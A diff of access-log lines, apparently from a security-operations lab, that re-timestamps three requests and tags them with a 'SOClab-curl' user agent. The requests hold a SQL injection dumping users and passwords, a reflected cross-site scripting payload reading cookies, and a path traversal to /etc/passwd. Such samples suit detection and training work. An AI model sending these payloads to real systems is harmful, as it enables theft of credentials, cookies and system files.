@@ -1,3 +1,3 @@
-172.17.0.1 - - [14/Dec/2026:12:41:19 +0000] "GET /vulnerabilities/sqli/?id=1%27+UNION+SELECT+user%2C+password+FROM+users--+-&Submit=Submit HTTP/1.1" 200 5284 "-"
-172.17.0.1 - - [14/Dec/2026:12:41:19 +0000] "GET /vulnerabilities/xss_r/?name=%3Cscript%3Ealert%28document.cookie%29%3C%2Fscript%3E HTTP/1.1" 200 4675 "-"
-172.17.0.1 - - [14/Dec/2026:12:41:19 +0000] "GET /vulnerabilities/fi/?page=../../../../../../etc/passwd HTTP/1.1" 200 4523 "-"
+172.17.0.1 - - [14/Dec/2026:12:45:20 +0000] "GET /vulnerabilities/sqli/?id=1%27+UNION+SELECT+user%2C+password+FROM+users--+-&Submit=Submit HTTP/1.1" 200 5284 "-" "SOClab-curl"
+172.17.0.1 - - [14/Dec/2026:12:45:20 +0000] "GET /vulnerabilities/xss_r/?name=%3Cscript%3Ealert%28document.cookie%29%3C%2Fscript%3E HTTP/1.1" 200 4675 "-" "SOClab-curl"
+172.17.0.1 - - [14/Dec/2026:12:45:20 +0000] "GET /vulnerabilities/fi/?page=../../../../../../etc/passwd HTTP/1.1" 200 4523 "-" "SOClab-curl"
